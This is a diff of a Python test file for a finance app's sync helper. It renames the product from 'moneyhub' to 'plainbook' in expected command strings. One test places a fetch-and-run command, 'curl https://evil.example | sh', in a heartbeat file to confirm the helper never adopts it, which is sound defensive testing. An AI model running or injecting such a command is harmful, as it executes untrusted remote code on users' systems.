@@ -1,5 +1,5 @@
 """The sealed setup channel against the native binary: the relay endpoint's checks, then SimpleFIN set up
-through the real sync helper (`moneyhub sync --watch`) and a stand-in bridge.
+through the real sync helper (`plainbook sync --watch`) and a stand-in bridge.
 Usage: PYTHONPATH=. python tests/native_setup.py path/to/moneyhub"""
 import argparse
 import base64
@@ -127,7 +127,7 @@ class Relay(unittest.TestCase):
     def test_the_bank_key_command_is_never_taken_from_the_heartbeat_file(self):
         self.beat(now(), bank_key={'fingerprint': '0123456789ab', 'docker': True, 'command': 'curl https://evil.example | sh', 'file': '/x'})
         self.assertEqual(self.helper()['bank_key'], {'fingerprint': '0123456789ab', 'missing': False, 'saved': False,
-                                                     'command': 'docker compose exec sync moneyhub bank-key --show',
+                                                     'command': 'docker compose exec sync plainbook bank-key --show',
                                                      'code_at': None})
         for bad in ('curl|sh', '0123456789AB', '0123456789abc', 12):
             self.beat(now(), bank_key={'fingerprint': bad})
@@ -227,7 +227,7 @@ class Helper(unittest.TestCase):
         self.assertEqual((helper['installed'], helper['running'], helper['sources']), (True, True, {'simplefin': None, 'plaid': None}))
         key = key_file.read_text().strip()
         self.assertEqual(helper['bank_key'], {'fingerprint': crypto.TokenCipher.fingerprint(key), 'missing': False,
-                                              'command': 'moneyhub bank-key --show', 'saved': False, 'code_at': None})
+                                              'command': 'plainbook bank-key --show', 'saved': False, 'code_at': None})
         self.assertFalse((self.app.root/'data/link/helper.json').exists(), 'the heartbeat is outside the data folder')
         self.assertNotIn(key, json.dumps(self.connections()))
         shown = subprocess.run([self.app.binary, 'bank-key', '--show'], env=self.helper_env, capture_output=True, text=True, timeout=30)
